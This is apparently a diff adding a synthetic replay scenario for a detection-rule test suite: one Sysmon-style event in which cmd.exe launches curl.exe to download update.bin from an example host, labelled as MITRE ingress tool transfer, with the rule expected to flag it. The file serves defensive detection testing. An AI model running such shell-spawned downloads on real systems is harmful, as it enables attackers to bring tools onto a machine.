@@ -1,0 +1,14 @@
+{
+  "$comment": "SPDX-License-Identifier: Apache-2.0. SPDX-FileCopyrightText: 2026 Axoltek (axoltek.net) and contributors. Harmless sample events (synthetic, RFC 5737 addresses, example names) replayed in memory through the detection rules. Nothing is run or sent.",
+  "schema": "axoltek.swarm.replay-scenario/1",
+  "scenario_id": "tool_download",
+  "techniques": ["T1105", "T1059.003"],
+  "phase": "foothold",
+  "expected": ["agentic_shell_spawns_downloader"],
+  "events": [
+    {"EventID": 1, "UtcTime": "2099-01-01 10:00:00.000", "Computer": "app-01.example.test",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Tools\\curl.exe",
+     "CommandLine": "curl.exe -o update.bin https://downloads.example.test/update.bin",
+     "SourceIp": "192.0.2.20"}
+  ]
+}
